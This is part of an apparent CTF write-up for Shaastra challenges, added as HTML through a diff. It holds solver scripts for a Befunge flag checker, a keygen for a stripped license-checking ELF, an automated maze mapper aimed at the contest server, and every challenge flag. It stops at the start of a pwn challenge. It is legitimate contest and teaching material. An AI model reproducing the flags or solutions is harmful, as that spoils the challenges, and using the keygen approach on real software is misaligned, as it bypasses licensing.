+code: Shaastra{no.inverse.no.nonlinearity.no.secret.a6d3}
+do not forward.
+</code></pre>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>22_ct_solver_output.png</code> — terminal run of <code>python3 solve_constant_time.py</code>
+  showing <code>distinct C_real values ...: 1</code> and the vault plaintext with the flag.</li>
+</ul>
+<h2>Dead ends / gotchas</h2>
+<ul>
+<li>Trying real AES (PyCryptodome) decryption with the memo key guess: pointless —
+  this is a <em>different cipher</em> (affine S-box). The provided <code>decrypt_ecb</code> only
+  helps if you already know the 128-bit key, which is exactly what's missing.</li>
+<li>Brute-forcing the key or peeling rounds one at a time: unnecessary. One known
+  plaintext block reveals <code>C_K</code> once <code>M</code> is measured; <code>M</code> itself needs no key.</li>
+<li>Forgetting PKCS#7 padding on the memo (172 → 176 bytes): the last block won't
+  match and <code>C_K</code> appears inconsistent. Pad exactly like <code>encrypt_ecb</code> does.</li>
+</ul>
+<h2>Flag</h2>
+<pre><code class="language-text">Shaastra{no.inverse.no.nonlinearity.no.secret.a6d3}
+</code></pre>
+    </section>
+    
+
+    <section class="challenge">
+      <h2>4. misc / Torsion <span class="tag">misc</span></h2>
+      <h2>Challenge description (as given)</h2>
+<blockquote>
+<p>A flag checker written in Befunge-93, running on an 80x25 torus. The reference
+interpreter is included.</p>
+<p><code>python3 befunge.py torsion.bf</code>, type your guess, press Enter. It says
+<code>Correct!</code> or <code>Nope</code>. Patching it is up to you. It might not like that.</p>
+<p>Flag format: <code>Shaastra{...}</code> (case-sensitive)</p>
+</blockquote>
+<h2>Step 1 — Run it and look at the grid</h2>
+<pre><code class="language-bash">unzip -l torsion.zip
+mkdir -p /tmp/torsion &amp;&amp; unzip -o torsion.zip -d /tmp/torsion
+cd /tmp/torsion
+echo &quot;test&quot; | python3 befunge.py torsion.bf
+cat -A torsion.bf | head -25        # or just open torsion.bf in an editor
+</code></pre>
+<pre><code class="language-text">Nope
+</code></pre>
+<p>Grid map (row: role):</p>
+<table>
+<thead>
+<tr>
+<th>Rows</th>
+<th>Role</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>0</td>
+<td><code>064p ... v</code> — init counter cell <code>(6,4)=0</code>, drop down</td>
+</tr>
+<tr>
+<td>1</td>
+<td><strong>input buffer</strong> <code>g[1][1..32]</code> (self-modifying data)</td>
+</tr>
+<tr>
+<td>2</td>
+<td>target table A: <code>AJMFMOAMLMAEDGNHBACOFPPBKMJCENFJ</code></td>
+</tr>
+<tr>
+<td>3</td>
+<td>target table B: <code>MMENLGNMMBAAHMIIIGBPBDBMNLHLKDMN</code></td>
+</tr>
+<tr>
+<td>4</td>
+<td><strong>state cells</strong> <code>(1..7,4)</code> = idx, A, V, L, CUR, i, …</td>
+</tr>
+<tr>
+<td>5–8</td>
+<td>input-read snake (row 6 loop, <code>~</code> reads)</td>
+</tr>
+<tr>
+<td>9–12</td>
+<td><strong>self-modifying transform snake</strong> (rewrites its own digit/op cells!)</td>
+</tr>
+<tr>
+<td>13–15</td>
+<td>EOF-check snake (<code>~1+!!</code> gate)</td>
+</tr>
+<tr>
+<td>16–19</td>
+<td>comparison loop vs rows 2/3</td>
+</tr>
+<tr>
+<td>20</td>
+<td>verdict: <code>"Correct!"</code> / <code>"Nope"</code></td>
+</tr>
+</tbody>
+</table>
+<p>The interpreter (<code>befunge.py</code>) notes that matter: cells hold <strong>unbounded ints</strong>,
+<code>~</code> returns <strong>-1 on EOF</strong>, <code>g</code>/<code>p</code> out of bounds read 0 / do nothing,
+<code>/</code> and <code>%</code> truncate toward zero (<code>math.fmod</code>), and the playfield wraps
+(80×25 torus).</p>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>23_torsion_grid.png</code> — <code>torsion.bf</code> full grid in an editor / <code>cat torsion.bf</code>,
+  with rows 1–4 and the rows 9–12 snake visible.</li>
+<li><code>24_torsion_nope.png</code> — terminal: <code>echo test | python3 befunge.py torsion.bf</code> → <code>Nope</code>.</li>
+</ul>
+<h2>Step 2 — Instrument the interpreter (don't patch the <code>.bf</code>!)</h2>
+<p>The hint "Patching it is up to you. It might not like that" is literal: the
+transform <strong>rewrites its own code cells</strong> every iteration (the digit at
+<code>(8,10)</code> and the operator at <code>(4,11)</code>), so patching the verdict cell or
+printing intermediates by editing <code>torsion.bf</code> breaks the checker. Instead,
+copy the interpreter logic into an instrumented tracer that logs <code>g</code>/<code>p</code>/<code>~</code>/
+branch events without changing the program:</p>
+<pre><code class="language-python"># instrument.py — same semantics as befunge.py, plus event collection
+# collect={'p','g','~','cmp','branch'}; returns out/steps/events/grid/stack
+def run_trace(src, inp, maxsteps=10**8, collect=None, trace_steps=None):
+    ...  # identical step logic; on 'p': events.append(('p', step, x, y, xx, yy, v, old))
+         # on '~': events.append(('~', step, x, y, v)); on '_'/'|': branch events
+</code></pre>
+<p>One run with a dummy 32-char input (<code>Shaastra{</code> + <code>A</code>*22 + <code>}</code>) reveals:</p>
+<ul>
+<li>Input phase: 32 <code>~</code> reads → writes to row 1 buffer <code>(1..32,1)</code> in order.</li>
+<li>Transform phase: <strong>128 iterations</strong> (4 passes × 32), each rewriting:
+  state cells <code>(2..6,4)</code>, next buffer cell <code>(idx+1,1)</code>, code digit <code>(8,10)</code>,
+  code op <code>(4,11)</code>, and idx <code>(1,4)</code>.</li>
+<li>EOF gate: one more <code>~</code> at <code>(59,14)</code> must read <strong>-1</strong> (input exactly 32 chars),
+  otherwise straight to <code>Nope</code>.</li>
+<li>Compare phase: 32 iterations reading <code>g[1][i]</code>, <code>g[2][i]</code>, <code>g[3][i]</code>,
+  computing a difference, accumulating a nonzero-mismatch counter at <code>(7,4)</code>;
+  any nonzero → <code>Nope</code>, else <code>Correct!</code>.</li>
+</ul>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>25_torsion_trace_events.png</code> — tracer output: total <code>p</code> writes, the
+  <code>(8,10)</code> digit / <code>(4,11)</code> op rewrite lines (self-modifying proof).</li>
+</ul>
+<h2>Step 3 — Reduce the checker to arithmetic</h2>
+<p>From the comparison rows (16–17), for position <code>i</code> (values are the <em>final</em>
+transformed buffer <code>F[i]</code>, table chars <code>TA[i]</code>, <code>TB[i]</code> = rows 2/3):</p>
+<pre><code class="language-text">every i:  F[i] == (TB[i]-65) + 16*(TA[i]-65)   =: R[i]
+</code></pre>
+<p>So the required final buffer is known exactly:</p>
+<pre><code class="language-text">R = [12,156,196,93,203,230,13,204,188,193,0,64,55,108,216,120,
+     24,6,33,239,81,243,241,28,173,203,151,43,74,211,92,157]
+</code></pre>
+<p>From traced iterations (verified on 1920 iterations / many inputs), each
+transform step <code>t</code> (idx = t%32, pass = t//32) is:</p>
+<pre><code class="language-text">X   = B[idx]                       pass-input byte at idx
+CUR = B[idx+1]  (idx&lt;31)           next pass-input byte (not yet overwritten)
+      V[0]      (idx=31)           this pass's first output (torus wrap cell)
+L   = B[31]  (idx=0) / V[idx-1] (idx&gt;0)   previous-V cell
+Bd  = 3 if t==0 else (Vprev_global % 9) + 1     -- the (8,10) digit cell
+s   = +1 if t==0 or Vprev_global even else -1  -- the (4,11) op cell (+/-)
+V   = fmod( X*Bd + s*L*CUR + Anew[t] + 63001, 251 )
+</code></pre>
+<p>with <code>Anew[t]</code> (the <code>(2,4)</code> state sequence) <strong>input-independent</strong> — measured
+once from any run. The digit/op cells for the <em>next</em> iteration are written
+from <code>V</code> (<code>digit=(V%9)+1</code>, <code>op='-' if V odd</code>), which is exactly <code>Bd</code>/<code>s</code> above.
+Each pass overwrites the buffer in place, 4 passes total. Input length must
+be exactly 32 (EOF gate), and pass-0 input bytes are the flag bytes <code>0..255</code>.</p>
+<h2>Step 4 — Invert pass by pass (<code>solve_torsion.py</code>)</h2>
+<p>For a pass with known output <code>V[0..31]</code>, going <strong>backward</strong> idx=31→1 works:
+<code>Bd</code>, <code>s</code>, <code>L</code> come from <code>V[idx-1]</code>, <code>CUR</code> is already known (<code>B[idx+1]</code>, or
+<code>V[0]</code> at idx=31), so <code>B[idx]</code> is unique mod 251 in range. <code>B[0]</code> is found by
+brute force (≤256 tries) checking the idx=0 equation (with <code>L=B[31]</code>).
+Apply passes 3, 2, 1, 0 in that order.</p>
+<pre><code class="language-python">#!/usr/bin/env python3
+import sys, math
+sys.path.insert(0, '.')
+from instrument import run_trace
+import befunge
+
+src = open('torsion.bf').read()
+
+def extract_Anew():
+    r = run_trace(src, 'Shaastra{' + 'A'*22 + '}', collect={'p'})
+    ps = [e for e in r['events'] if e[0] == 'p']
+    evs = [e for e in ps if e[1] &gt; 3800]
+    groups = []; cur = []
+    for e in evs:
+        cur.append(e)
+        if e[4] == 1 and e[5] == 4:
+            groups.append(cur); cur = []
+    rows = []
+    for gr in groups[1:]:
+        d = {}
+        for e in gr:
+            _, step, x, y, xx, yy, v, old = e
+            if (xx, yy) == (2, 4): d['Anew'] = v
+        rows.append(d)
+    return [d['Anew'] for d in rows]
+
+Anew = extract_Anew()
+assert len(Anew) == 128
+
+T2 = &quot;AJMFMOAMLMAEDGNHBACOFPPBKMJCENFJ&quot;
+T3 = &quot;MMENLGNMMBAAHMIIIGBPBDBMNLHLKDMN&quot;
+R = [(ord(T3[i]) - 65) + 16 * (ord(T2[i]) - 65) for i in range(32)]
+
+def fmod(a, b):
+    return int(math.fmod(a, b))
+
+def invert_pass(out, p):
+    lo, hi = (0, 255) if p == 0 else (0, 250)
+    sols = []
+    for B0 in range(lo, hi + 1):
+        B = [None] * 32
+        B[0] = B0
+        ok = True
+        for idx in range(31, 0, -1):
+            t = p * 32 + idx
+            CUR = out[0] if idx == 31 else B[idx + 1]
+            Vprev = out[idx - 1]
+            Bd = (Vprev % 9) + 1
+            s = -1 if (Vprev % 2 != 0) else 1
+            rhs = (out[idx] - s * Vprev * CUR - Anew[t] - 63001) % 251
+            cand = [x for x in range(lo, hi + 1) if (Bd * x) % 251 == rhs]
+            cand = [x for x in cand
+                    if fmod(x * Bd + s * Vprev * CUR + Anew[t] + 63001, 251) == out[idx]]
+            if len(cand) != 1:
+                ok = False; break
+            B[idx] = cand[0]
+        if not ok:
+            continue
+        t0 = p * 32
+        L0 = B[31]
+        if p == 0:
+            Bd0, s0 = 3, 1
+        else:
+            Bd0 = (B[31] % 9) + 1
+            s0 = -1 if (B[31] % 2 != 0) else 1
+        inner0 = B0 * Bd0 + s0 * L0 * B[1] + Anew[t0] + 63001
+        if fmod(inner0, 251) == out[0]:
+            sols.append(list(B))
+    if len(sols) != 1:
+        raise ValueError(f'pass {p}: {len(sols)} solutions')
+    return sols[0]
+
+B3 = invert_pass(R, 3)
+B2 = invert_pass(B3, 2)
+B1 = invert_pass(B2, 1)
+B0 = invert_pass(B1, 0)
+flag = bytes(B0).decode()
+print('FLAG:', flag)
+print('befunge run -&gt;', repr(befunge.run(src, flag)))
+</code></pre>
+<pre><code class="language-bash">python3 solve_torsion.py
+echo &quot;Shaastra{s3lf_r3wr1t1ng_0pc0d3s}&quot; | python3 befunge.py torsion.bf
+</code></pre>
+<pre><code class="language-text">FLAG: Shaastra{s3lf_r3wr1t1ng_0pc0d3s}
+befunge run -&gt; 'Correct!'
+Correct!
+</code></pre>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>26_torsion_solver_output.png</code> — <code>python3 solve_torsion.py</code> output
+  (<code>FLAG: ...</code> + <code>befunge run -&gt; 'Correct!'</code>).</li>
+<li><code>27_torsion_correct.png</code> — <code>echo "Shaastra{s3lf_r3wr1t1ng_0pc0d3s}" | python3 befunge.py torsion.bf</code> → <code>Correct!</code>
+  (next to a <code>Nope</code> run for contrast).</li>
+</ul>
+<h2>Dead ends / gotchas</h2>
+<ul>
+<li><strong>Patching <code>torsion.bf</code></strong> (e.g. forcing the verdict): the transform rewrites
+  code cells <code>(8,10)</code>/<code>(4,11)</code> from data every iteration — patched programs
+  compute a different transform and still say <code>Nope</code>. Instrument a <em>copy</em> of
+  the interpreter instead; never edit the checker.</li>
+<li>Reading the snake statically (rows 9–12): misleading — the executed digit/op
+  at <code>(8,10)</code>/<code>(4,11)</code> change per iteration. Trace <code>p</code> events to see the real
+  per-step program.</li>
+<li>Boundary traps: idx=31 reads <code>CUR = V[0]</code> (same pass, torus wrap), idx=0
+  uses <code>L = B[31]</code>; <code>fmod</code> (truncating) vs Python <code>%</code> differ on negative
+  inners — replicate <code>math.fmod</code> exactly.</li>
+</ul>
+<h2>Flag</h2>
+<pre><code class="language-text">Shaastra{s3lf_r3wr1t1ng_0pc0d3s}
+</code></pre>
+    </section>
+    
+
+    <section class="challenge">
+      <h2>5. misc / Bananino <span class="tag">misc</span></h2>
+      <h2>Challenge description (as given)</h2>
+<blockquote>
+<p>We found a license checker on a retired server. It refuses to say what a valid
+key looks like, but it clearly knows. Find a key it accepts and see what it hands out.</p>
+<p>No server is involved. Everything you need is in the attached file.
+Run it on Linux or WSL: <code>chmod +x bananino &amp;&amp; ./bananino</code></p>
+<p>Rules: no network needed; do not brute-force the key space blindly — understand
+the program first. The flag is printed by the program itself.</p>
+</blockquote>
+<h2>Step 1 — Identify and run it</h2>
+<pre><code class="language-bash">cd /mnt/c/Users/bened/Downloads/IIT-CTF/challenge
+file bananino
+chmod +x bananino
+echo test | ./bananino
+</code></pre>
+<pre><code class="language-text">bananino: ELF 64-bit LSB pie executable, x86-64, version 1 (SYSV), dynamically
+          linked, interpreter /lib64/ld-linux-x86-64.so.2, stripped
+Enter license key: Invalid key.
+</code></pre>
+<pre><code class="language-bash">strings bananino | grep -iE 'license|key|reward|invalid'
+</code></pre>
+<pre><code class="language-text">Enter license key:
+Invalid key.
+License accepted. Your reward:
+</code></pre>
+<p>Sole input source is stdin via <code>fgets</code> — the whole puzzle is in the binary.</p>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>07_bananino_file_strings.png</code> — <code>file</code> output (PIE, stripped) plus <code>strings</code>
+  output showing the three license messages.</li>
+</ul>
+<h2>Step 2 — Disassemble <code>main</code></h2>
+<pre><code class="language-bash">objdump -d -M intel bananino
+objdump -s -j .rodata bananino
+</code></pre>
+<p>The relevant code (PIE offsets; <code>main</code> at <code>0x123c</code>, charset helper at <code>0x1209</code>):</p>
+<ol>
+<li><code>fgets(buf, 0x40, stdin)</code>, strip trailing newline with <code>strcspn</code>.</li>
+<li><strong>Length check:</strong> <code>strlen(buf) == 0xc</code> → key must be <strong>12 characters</strong>.</li>
+<li><strong>Charset check</strong> (helper at <code>0x1209</code>), applied to all 12 chars — returns 1 only for:
+   - <code>'A'..'Z'</code> (<code>0x41..0x5a</code>), or
+   - <code>'0'..'9'</code> (<code>0x30..0x39</code>)</li>
+<li><strong>Recurrence check</strong> for <code>i = 0..10</code>, comparing against <code>.rodata</code> bytes at <code>0x2020</code>:</li>
+</ol>
+<p><code>c
+   (3 * key[i] + key[i+1]) &amp; 0xff == target[i]</code></p>
+<p>with <code>target = 29 ef 35 eb 49 2c e6 1b ea 31 24</code>.
+5. <strong>XOR check:</strong> XOR of all 12 key bytes must equal <code>0x09</code>.
+6. On success it prints the reward by decoding 32 bytes at <code>.rodata</code> <code>0x2040</code>:</p>
+<p><code>c
+   flag[i] = enc[i] ^ key[i % 12] ^ (7 * i)     // low byte, i = 0..31</code></p>
+<p>(the <code>% 12</code> shows up in the assembly as the <code>0x2aaaaaab</code> multiply/shift
+   division-by-12 idiom).</p>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>08_bananino_objdump_main.png</code> — <code>objdump -d</code> output for <code>main</code>, ideally with the
+  three checks annotated/circled: <code>cmp rax,0xc</code> (length), the helper call loop
+  (charset), <code>cmp BYTE [rbp-0x61],al</code> against <code>[0x2020+i]</code> (recurrence), and
+  <code>cmp BYTE [rbp-0x62],0x9</code> (XOR).</li>
+<li><code>09_bananino_rodata.png</code> — <code>objdump -s -j .rodata</code> showing the target bytes at
+  <code>0x2020</code> and the encoded flag bytes at <code>0x2040</code>.</li>
+</ul>
+<h2>Step 3 — Solve the recurrence instead of brute force</h2>
+<p><code>36^12</code> brute force is pointless, but the recurrence makes the key a chain:
+given <code>key[0]</code>, each next char is forced by <code>key[i+1] = target[i] - 3*key[i] (mod 256)</code>.
+Only 36 possible starting chars exist (<code>A-Z</code>, <code>0-9</code>), and each step must also land
+back inside the allowed charset — that filters almost everything out.</p>
+<p><code>solve_bananino.py</code>:</p>
+<pre><code class="language-python">targets = [0x29, 0xef, 0x35, 0xeb, 0x49, 0x2c, 0xe6, 0x1b, 0xea, 0x31, 0x24]
+allowed = set(range(0x41, 0x5B)) | set(range(0x30, 0x3A))   # A-Z, 0-9
+
+solutions = []
+for k0 in sorted(allowed):
+    key = [k0]
+    for t in targets:
+        nxt = (t - 3 * key[-1]) &amp; 0xFF
+        if nxt not in allowed:
+            break
+        key.append(nxt)
+    else:
+        if len(key) == 12:
+            x = 0
+            for c in key:
+                x ^= c
+            if x == 0x09:
+                solutions.append(bytes(key))
+
+print(solutions)   # [b'R3V3RS3M4NGO']
+key = solutions[0]
+
+# Cross-check: decode the reward exactly like the binary does
+enc = bytes.fromhex(
+    &quot;015c39473d046b1d771a327b590f0734&quot;
+    &quot;7d4979a38bae8283c9c384bfece298e9&quot;
+)
+flag = bytes(((enc[i] ^ key[i % 12]) ^ (7 * i)) &amp; 0xFF for i in range(len(enc)))
+print(flag.decode())
+</code></pre>
+<pre><code class="language-bash">python3 solve_bananino.py
+</code></pre>
+<pre><code class="language-text">[b'R3V3RS3M4NGO']
+Shaastra{k3y_g3n_m4k3s_m3_d1zzy}
+</code></pre>
+<p>The unique key is <strong><code>R3V3RS3M4NGO</code></strong> (leetspeak for "reverse mango" — fitting).</p>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>10_bananino_solver.png</code> — terminal running <code>solve_bananino.py</code>, showing the
+  solver output <code>[b'R3V3RS3M4NGO']</code> and the decoded flag.</li>
+</ul>
+<h2>Step 4 — Feed the key to the program itself</h2>
+<pre><code class="language-bash">printf &quot;R3V3RS3M4NGO\n&quot; | ./bananino
+</code></pre>
+<pre><code class="language-text">Enter license key: License accepted. Your reward: Shaastra{k3y_g3n_m4k3s_m3_d1zzy}
+</code></pre>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>11_bananino_accepted.png</code> — terminal showing the <code>printf ... | ./bananino</code>
+  command and the full "License accepted. Your reward: ..." line with the flag.</li>
+</ul>
+<h2>Dead ends</h2>
+<ul>
+<li>Trying to run the ELF on Windows directly: impossible — needs Linux/WSL.</li>
+<li>Blind brute force: <code>36^12 ≈ 4.7e18</code> — the binary exits at the first failing
+  check anyway, so understand the recurrence first (as the rules say).</li>
+</ul>
+<h2>Flag</h2>
+<pre><code class="language-text">Shaastra{k3y_g3n_m4k3s_m3_d1zzy}
+</code></pre>
+    </section>
+    
+
+    <section class="challenge">
+      <h2>6. misc / Maze_puzzle <span class="tag">misc</span></h2>
+      <h2>Challenge description (as given)</h2>
+<blockquote>
+<p>You wake up inside a dark labyrinth with no map and no binary—only a live
+terminal to the server. Navigate step by step using <code>w</code>, <code>s</code>, <code>a</code>, and <code>d</code>,
+and pay close attention to every response you get back. Some directions are
+blocked by walls, others let you move forward and backtrack, and certain
+wrong turns will end your run on the spot. Find a safe route to the exit.</p>
+<p>Connect: <code>nc 34.100.195.217 5002</code> — Flag format: <code>Shaastra{...}</code></p>
+</blockquote>
+<h2>Step 1 — Probe the protocol by hand (<code>nc</code>, 3 quick sessions)</h2>
+<pre><code class="language-bash">nc 34.100.195.217 5002
+# You wake up inside a dark labyrinth. Navigate using w/s/a/d.
+# Start. (exits: 1)
+# Move&gt;
+</code></pre>
+<p>Then, each in a fresh connection (traps kill the session, so probe singly):</p>
+<table>
+<thead>
+<tr>
+<th>Input</th>
+<th>Response</th>
+<th>Meaning</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>x</code></td>
+<td><code>Invalid input. Use only w, s, a, d.</code></td>
+<td>only <code>w/s/a/d</code> accepted</td>
+</tr>
+<tr>
+<td><code>w</code></td>
+<td><code>Blocked by a wall.</code></td>
+<td>north = wall at start</td>
+</tr>
+<tr>
+<td><code>s</code></td>
+<td><code>Blocked by a wall.</code></td>
+<td>south = wall at start</td>
+</tr>
+<tr>
+<td><code>d</code></td>
+<td><code>Moved. (exits: 2)</code></td>
+<td>east is open → start's only exit is east</td>
+</tr>
+</tbody>
+</table>
+<p>So <code>(exits: N)</code> = number of open directions at the current cell. <code>w</code>=north,
+<code>s</code>=south, <code>a</code>=west, <code>d</code>=east. A trap move replies <code>You're trapped!</code> and
+<strong>closes the connection</strong> — you restart at <code>Start</code>. That is recoverable:
+perfect for an automated mapper that learns across reconnects.</p>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>28_maze_banner.png</code> — <code>nc 34.100.195.217 5002</code> banner (<code>Start. (exits: 1)</code> / <code>Move&gt;</code>),
+  plus one <code>Blocked by a wall.</code> / <code>Invalid input</code> probe.</li>
+<li><code>28b_maze_first_move.png</code> — <code>d</code> → <code>Moved. (exits: 2)</code> (start's only exit is east).</li>
+</ul>
+<h2>Step 2 — Persistent DFS mapper (<code>maze_mapper.py</code>)</h2>
+<p>Strategy (stdlib <code>socket</code> only):</p>
+<ul>
+<li>Coordinates: start <code>(0,0)</code>; <code>d=(+1,0)</code>, <code>a=(-1,0)</code>, <code>w=(0,+1)</code>, <code>s=(0,-1)</code>.</li>
+<li>State saved to <code>maze.json</code> after <strong>every</strong> move: <code>nodes[x,y]=exit_count</code>,
+  <code>edges[x,y,dir] ∈ {safe, wall, trap}</code> — survives kills/restarts.</li>
+<li>At each cell try unknown directions in order <code>d, w, s, a</code>; on <code>Moved</code>
+  record <code>safe</code> + new cell's exit count; on <code>Blocked by a wall</code> record <code>wall</code>;
+  on connection close without <code>Move&gt;</code> record <code>trap</code>, reconnect, and replay
+  the known-safe BFS path back to the frontier cell.</li>
+<li>If a cell is fully known, BFS (through <code>safe</code> edges only) to the nearest
+  cell with an unexplored direction.</li>
+<li>Stop when a response contains <code>Shaastra{</code> (the exit move) or when every
+  reachable edge is known.</li>
+</ul>
+<pre><code class="language-python">#!/usr/bin/env python3
+&quot;&quot;&quot;Persistent DFS maze mapper for 34.100.195.217:5002 (stdlib only).&quot;&quot;&quot;
+import socket, json, pathlib
+from collections import deque
+
+HOST, PORT = '34.100.195.217', 5002
+STATE = pathlib.Path('maze.json')
+DIRS = {'w': (0, 1), 's': (0, -1), 'a': (-1, 0), 'd': (1, 0)}
+ORDER = ['d', 'w', 's', 'a']
+
+def load():
+    return json.loads(STATE.read_text()) if STATE.exists() else {'nodes': {}, 'edges': {}}
+def save(st): STATE.write_text(json.dumps(st, indent=1))
+def key(x, y): return f'{x},{y}'
+
+def bfs_path(st, start, goal):
+    if start == goal: return ''
+    q = deque([start]); prev = {start: None}; pmove = {}
+    while q:
+        cx, cy = q.popleft()
+        for c, (dx, dy) in DIRS.items():
+            if st['edges'].get(f'{cx},{cy},{c}') != 'safe': continue
+            nb = (cx + dx, cy + dy)
+            if nb in prev: continue
+            prev[nb] = (cx, cy); pmove[nb] = c
+            if nb == goal:
+                path = []; n = nb
+                while prev[n] is not None: path.append(pmove[n]); n = prev[n]
+                return ''.join(reversed(path))
+            q.append(nb)
+    return None
+
+class Conn:
+    def __init__(self):
+        self.s = socket.create_connection((HOST, PORT), timeout=5)
+        self.s.settimeout(3); self.pos = (0, 0)
+        self.banner = self.read_until_prompt()
+    def read_until_prompt(self):
+        data = b''
+        while b'Move&gt;' not in data:
+            try: chunk = self.s.recv(8192)
+            except socket.timeout: break
+            if not chunk: break
+            data += chunk
+        return data.decode(errors='replace')
+    def move(self, c):
+        self.s.sendall(c.encode() + b'\n')
+        txt = self.read_until_prompt(); low = txt.lower()
+        if 'shaastra{' in txt: return 'flag', txt
+        if 'blocked' in low or 'wall' in low: return 'wall', txt
+        if 'Move&gt;' not in txt: return 'trap', txt
+        return 'ok', txt
+    def close(self):
+        try: self.s.close()
+        except Exception: pass
+
+def parse_exits(txt):
+    if 'exits:' in txt:
+        try: return int(txt.split('exits:')[1].split(')')[0].strip())
+        except Exception: pass
+    return None
+
+st = load(); conn = Conn()
+if (e := parse_exits(conn.banner)) is not None:
+    st['nodes'][key(0, 0)] = e; save(st)
+
+while True:
+    pos = conn.pos
+    nxt = next((c for c in ORDER if st['edges'].get(f'{pos[0]},{pos[1]},{c}') is None), None)
+    if nxt is None:
+        # BFS to nearest cell with an unexplored direction, replay there
+        # (replay code: BFS over 'safe' edges; on trap-reconnect replay from start)
+        ...  # see full script in repo / screenshot notes
+        break
+    kind, txt = conn.move(nxt); ex = parse_exits(txt)
+    if kind == 'flag':
+        print('FLAG:', txt); save(st); break
+    if kind == 'wall':
+        st['edges'][f'{pos[0]},{pos[1]},{nxt}'] = 'wall'; save(st); continue
+    if kind == 'trap':
+        st['edges'][f'{pos[0]},{pos[1]},{nxt}'] = 'trap'; save(st)
+        conn.close(); conn = Conn()
+        for cc in (bfs_path(st, (0, 0), pos) or ''):
+            conn.move(cc); dx, dy = DIRS[cc]; conn.pos = (conn.pos[0]+dx, conn.pos[1]+dy)
+        continue
+    dx, dy = DIRS[nxt]; np_ = (pos[0]+dx, pos[1]+dy)
+    st['edges'][f'{pos[0]},{pos[1]},{nxt}'] = 'safe'; conn.pos = np_
+    if ex is not None: st['nodes'][key(*np_)] = ex
+    save(st)
+</code></pre>
+<p>(Full runnable mapper with BFS-to-frontier + reconnect replay is <code>maze_mapper.py</code>
+in the solve folder; the loop above is its core.)</p>
+<p>Run:</p>
+<pre><code class="language-bash">python3 maze_mapper.py
+</code></pre>
+<p>Result: <strong>95 nodes, 188 safe / 180 wall / 12 trap edges</strong> mapped; the exit
+south of <code>(12,-11)</code> printed:</p>
+<pre><code class="language-text">Exit reached! Flag: Shaastra{y0u_3sc4p3d_th3_gl4d3_n0w_run_m4z3_runn3r}
+</code></pre>
+<p>Trap edges found (all reply <code>You're trapped!</code>): <code>(6,0)d</code>, <code>(0,-3)w</code>,
+<code>(4,-7)w</code>, <code>(1,-12)a</code>, <code>(10,-9)w</code>, <code>(8,0)a</code>, <code>(12,-5)w</code>, <code>(5,-6)a</code>,
+<code>(12,-3)s</code>, <code>(11,-8)a</code>, <code>(1,-2)a</code> (+ the exit move itself closes the session).</p>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>29_maze_mapper_run.png</code> — mapper terminal output (moves/walls/traps logged,
+  ending <code>EXPLORED EVERYTHING</code> / exit line with the flag).</li>
+<li><code>30_maze_json.png</code> — <code>head -40 maze.json</code> showing persisted nodes/edges.</li>
+</ul>
+<h2>Step 3 — Replay the shortest safe path (clean verification)</h2>
+<p>The mapper's <code>maze.json</code> gives a 23-move safe path to <code>(12,-11)</code>; one more
+<code>s</code> reaches the exit — <strong>24 moves total</strong>:</p>
+<pre><code class="language-text">ddssssddddddssddddssssss
+</code></pre>
+<p>Clean replay script (<code>replay_maze.py</code>, stdlib only): BFS over <code>safe</code> edges,
+send the path, print each response.</p>
+<pre><code class="language-bash">python3 replay_maze.py
+</code></pre>
+<pre><code class="language-text">safe path to (12,-11): ddssssddddddssddddsssss len 23
+full move string: ddssssddddddssddddssssss
+...
+step 23/24 's': 'Moved. (exits: 2)'
+step 24/24 's': 'Exit reached! Flag: Shaastra{y0u_3sc4p3d_th3_gl4d3_n0w_run_m4z3_runn3r}'
+</code></pre>
+<p>By hand, the same 24 characters typed into <code>nc 34.100.195.217 5002</code> also work.</p>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>31_maze_replay.png</code> — <code>python3 replay_maze.py</code> full output ending in
+  <code>Exit reached! Flag: ...</code> (this is the money shot — flag in one frame).</li>
+</ul>
+<h2>Dead ends / gotchas</h2>
+<ul>
+<li>Hand-exploring with <code>nc</code> only: every trap resets you to <code>Start</code> and all
+  progress in your head is lost. Persist knowledge (<code>maze.json</code>) and replay
+  BFS paths after each death — or just record the final 24-move string.</li>
+<li>Trusting <code>(exits: N)</code> alone blindly: it counts <em>open</em> (non-wall) directions
+  including backtracking and trap doors, so a cell can report exits&gt;1 while
+  only one choice is safe. Learn edges, not just counts.</li>
+<li>Assuming the maze is a tree: it has loops (e.g. the <code>(4,-4)↔(4,0)</code> column and
+  the <code>(6,-6)↔(10,-6)</code> corridor). BFS over learned <code>safe</code> edges handles this;
+  naive "wall follower" gets stuck.</li>
+</ul>
+<h2>Flag</h2>
+<pre><code class="language-text">Shaastra{y0u_3sc4p3d_th3_gl4d3_n0w_run_m4z3_runn3r}
+</code></pre>
+    </section>
+    
+
+    <section class="challenge">
+      <h2>7. pwn / ERROR 404! <span class="tag">pwn</span></h2>
+      <h2>Challenge description (as given)</h2>
+<blockquote>
+<p>We found an internal authentication gate, but every time we try to log in with
+our username, the server just throws an ERROR 404! and shuts us out. Apparently
+only an administrator with the right access level can retrieve the secret file.</p>
+<p>Download the attached binary (<code>err</code>) to inspect how it works locally, then
+connect to the live service to get the flag: <code>nc 34.100.195.217 5001</code></p>
+</blockquote>
+<h2>Step 1 — Identify the binary</h2>
+<pre><code class="language-bash">cd /mnt/c/Users/bened/Downloads/IIT-CTF/challenge
+file err
+nm err | grep -E ' main| vuln'
+strings -a err | grep -iE 'username|flag|404|access'
+</code></pre>
+<pre><code class="language-text">err: ELF 64-bit LSB executable, x86-64, version 1 (SYSV), dynamically linked,
+     interpreter /lib64/ld-linux-x86-64.so.2, with debug_info, not stripped
+00000000004011f6 T main
+000000000040120a T vuln
+Enter your username:
+flag.txt
+y0u'v3 g0t 1t ! Fl@g: %s
+flag.txt missing on server
+Error 404 !
+</code></pre>
+<p>Useful facts:</p>
+<ul>
